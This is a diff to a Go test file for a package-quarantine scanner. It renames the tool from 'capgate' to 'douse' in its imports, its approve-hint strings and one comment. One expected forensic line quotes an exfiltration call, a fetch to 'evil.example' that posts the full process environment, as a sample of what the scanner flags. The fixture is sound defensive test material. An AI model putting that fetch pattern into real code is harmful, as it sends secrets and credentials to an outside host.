@@ -8,8 +8,8 @@ import (
 	"testing"
 	"time"
 
-	"github.com/akhilkinnera01/capgate/internal/model"
-	"github.com/akhilkinnera01/capgate/internal/osv"
+	"github.com/akhilkinnera01/douse/internal/model"
+	"github.com/akhilkinnera01/douse/internal/osv"
 )
 
 func TestEvaluate_ZeroDeltaFastLane(t *testing.T) {
@@ -115,7 +115,7 @@ func TestEvaluate_BehavioralCouplingQuarantineAndForensicLines(t *testing.T) {
 	if dec.ForensicLines[0] != `dist/index.js:42 — outbound fetch call [fetch("https://evil.example", {body: JSON.stringify(process.env)})]` {
 		t.Fatalf("unexpected forensic line format: %q", dec.ForensicLines[0])
 	}
-	wantApprove := "capgate approve cool-logger@1.0.1 --sha512 deadbeefcafebabe1234"
+	wantApprove := "douse approve cool-logger@1.0.1 --sha512 deadbeefcafebabe1234"
 	if last := dec.ForensicLines[len(dec.ForensicLines)-1]; last != wantApprove {
 		t.Fatalf("expected approve hint %q, got %q", wantApprove, last)
 	}
@@ -339,7 +339,7 @@ func TestEvaluate_ForensicLinesBoundedAndCapped(t *testing.T) {
 	if dec.Decision != model.DecisionQuarantine {
 		t.Fatalf("expected QUARANTINE, got %s", dec.Decision)
 	}
-	// 5 evidence lines + 1 capgate approve hint = 6 total.
+	// 5 evidence lines + 1 douse approve hint = 6 total.
 	if len(dec.ForensicLines) != 6 {
 		t.Fatalf("expected 5 evidence lines + 1 approve line = 6, got %d (%+v)", len(dec.ForensicLines), dec.ForensicLines)
 	}
